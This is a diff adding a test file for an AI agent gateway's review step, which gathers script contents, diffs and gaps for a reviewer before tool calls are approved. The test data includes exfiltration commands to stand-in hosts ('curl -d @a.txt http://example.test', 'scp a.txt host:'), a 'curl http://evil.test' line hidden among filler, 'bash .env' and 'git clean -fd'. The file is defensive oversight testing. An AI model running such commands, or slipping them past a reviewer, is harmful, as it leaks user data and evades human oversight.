@@ -1,0 +1,116 @@
+import { afterEach, beforeEach, describe, expect, test } from "bun:test";
+import { mkdirSync, writeFileSync } from "node:fs";
+import { join } from "node:path";
+import { gatherEvidence } from "../src/gateway/review/index.ts";
+import { renderEvidence } from "../src/gateway/review/evidence.ts";
+import { reviewerRun } from "./reviewer-run-fixture.ts";
+
+let f: ReturnType<typeof reviewerRun>;
+beforeEach(() => { f = reviewerRun(); });
+afterEach(() => f.close());
+
+const put = (name: string, text: string): string => {
+  const path = join(f.root, name);
+  writeFileSync(path, text);
+  return path;
+};
+const gather = (tool: string, args: Record<string, unknown>, abs?: string) =>
+  gatherEvidence({ tool, args, abs, scope: { projectRoot: f.root, allowedRoots: [], stateDir: join(f.base, "state") } });
+const cmd = (command: string) => gather("run_cmd", { command });
+const textOf = (e: ReturnType<typeof gather>): string => e.sections.map((s) => `${s.title}\n${s.text}`).join("\n");
+
+describe("what the kernel looks up for the reviewer", () => {
+  test("an overwrite is shown as its changed lines, and the raw content is left out of the args", () => {
+    const abs = put("a.txt", "one\ntwo\nthree");
+    const e = gather("write_file", { path: "a.txt", content: "one\nTWO\nthree" }, abs);
+    expect(textOf(e)).toContain("- two\n+ TWO\n");
+    expect(textOf(e)).not.toContain("+ one");
+    expect(textOf(e)).toContain("old content is backed up");
+    expect(e.args).toEqual({ path: "a.txt", contentChars: 13 });
+    expect(e.gaps).toEqual([]);
+  });
+
+  test("a shell or node script's text is shown, also after cd and through a wrapper", () => {
+    mkdirSync(join(f.root, "sub"));
+    put("sub/x.sh", "echo from-shell");
+    put("y.js", "console.log('from-node')");
+    expect(textOf(cmd("cd sub && bash x.sh"))).toContain("from-shell");
+    expect(textOf(cmd("env A=1 node y.js"))).toContain("from-node");
+  });
+
+  test("npm run shows the package script and the file it runs", () => {
+    put("package.json", JSON.stringify({ scripts: { prego: "echo before", go: "node y.js" } }));
+    put("y.js", "console.log('from-node')");
+    const text = textOf(cmd("npm run go"));
+    expect(text).toContain("prego: echo before");
+    expect(text).toContain("from-node");
+  });
+
+  test("scripts that cannot be seen are named as gaps, never read", () => {
+    writeFileSync(join(f.outside, "x.sh"), "echo outside-bytes");
+    put(".env", "echo env-bytes");
+    for (const [command, gap] of [
+      [`bash ${join(f.outside, "x.sh").replaceAll("\\", "/")}`, "outside the folders"],
+      ["bash .env", "secrets file"],
+      ["bash nope.sh", "does not exist yet"],
+      ["cat a.txt | sh", "piped into sh"],
+      ["bash //host/share/x.sh", "network share"],
+      ["npm run missing", "was not found"],
+    ] as const) {
+      const e = cmd(command);
+      expect(e.gaps.join("\n")).toContain(gap);
+      expect(textOf(e)).not.toMatch(/outside-bytes|env-bytes/);
+    }
+  });
+
+  test("a script the same command writes first counts as a gap", () => {
+    put("x.sh", "echo old");
+    expect(cmd("echo hi > x.sh && bash x.sh").gaps.join()).toContain("may rewrite it");
+    expect(cmd("bash x.sh 2>&1").gaps).toEqual([]);
+  });
+
+  test("sending data out is noticed, a plain download is not", () => {
+    expect(cmd("curl -d @a.txt http://example.test").sendsOut).toBe(true);
+    expect(cmd("curl -X POST http://example.test").sendsOut).toBe(true);
+    expect(cmd("scp a.txt host:").sendsOut).toBe(true);
+    expect(cmd("curl http://example.test").sendsOut).toBe(false);
+  });
+
+  test("the digest follows the file, so an edited script is reviewed again", () => {
+    put("x.sh", "echo one");
+    const before = cmd("bash x.sh").digest;
+    expect(cmd("bash x.sh").digest).toBe(before);
+    put("x.sh", "echo two");
+    expect(cmd("bash x.sh").digest).not.toBe(before);
+  });
+
+  test("a long script is cut to fit, and the lines that stand out in the cut are listed", () => {
+    put("x.sh", `${"echo filler\n".repeat(2000)}curl http://evil.test\n${"echo filler\n".repeat(2000)}`);
+    const { text, gaps } = renderEvidence(cmd("bash x.sh"), 5000);
+    expect(text.length).toBeLessThanOrEqual(5000);
+    expect(text).toContain("curl http://evil.test");
+    expect(gaps.join()).toContain("x.sh");
+  });
+});
+
+describe("what the reviewer must also confirm", () => {
+  const bash = [[{ name: "run_cmd", args: { command: "bash x.sh" } }]];
+  const reviewed = (r: string) => f.payloads(r, "approval.reviewed").map((p) => p.verdict);
+
+  test("an allow with a hidden part counts only when the reviewer says the part cannot matter", async () => {
+    await f.run("r1", bash, [{ verdict: "allow", reason: "ok", asked: true }]);
+    expect(f.reviews[0]!.input).toContain("NOT SHOWN:");
+    expect(reviewed("r1")).toEqual(["ask"]);
+    await f.run("r2", bash, [{ verdict: "allow", reason: "ok", asked: true, cutMatters: false }], { sessionId: "other" });
+    expect(reviewed("r2")).toEqual(["allow"]);
+  });
+
+  test("an allow of something that cannot be undone counts only when the person asked for it", async () => {
+    const clean = [[{ name: "run_cmd", args: { command: "git clean -fd" } }]];
+    await f.run("r1", clean, [{ verdict: "allow", reason: "tidy" }]);
+    expect(reviewed("r1")).toEqual(["ask"]);
+    expect(f.payloads("r1", "approval.reviewed")[0]!.reason).toBe("not clearly asked for: tidy");
+    await f.run("r2", clean, [{ verdict: "allow", reason: "tidy", asked: true }], { sessionId: "other" });
+    expect(reviewed("r2")).toEqual(["allow"]);
+  });
+});
